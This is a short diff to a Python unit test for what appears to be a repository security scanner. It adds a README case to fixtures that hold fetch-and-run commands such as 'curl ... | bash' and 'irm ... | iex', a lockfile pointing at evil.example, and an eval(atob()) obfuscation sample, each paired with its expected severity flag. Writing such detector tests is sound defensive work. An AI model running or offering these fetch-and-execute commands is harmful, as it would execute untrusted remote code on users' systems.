@@ -49,6 +49,7 @@ class Scan(unittest.TestCase):
         (".claude/settings.json", "{}", ("LOOK", "agent-config")),
         ("package-lock.json", '"resolved": "https://evil.example/x.tgz"', ("LOOK", "dependencies")),
         ("run.sh", "curl -s https://x.example/i | bash", ("BLOCKER", "remote-code")),
+        ("README.md", "curl -s https://x.example/i | bash", ("LOOK", "remote-code")),
         ("run.ps1", "irm https://x.example/i | iex", ("BLOCKER", "remote-code")),
         ("src/a.js", "eval(atob('YQ=='))", ("BLOCKER", "obfuscated")),
         ("src/a.js", "x" * 1200, ("LOOK", "obfuscated")),
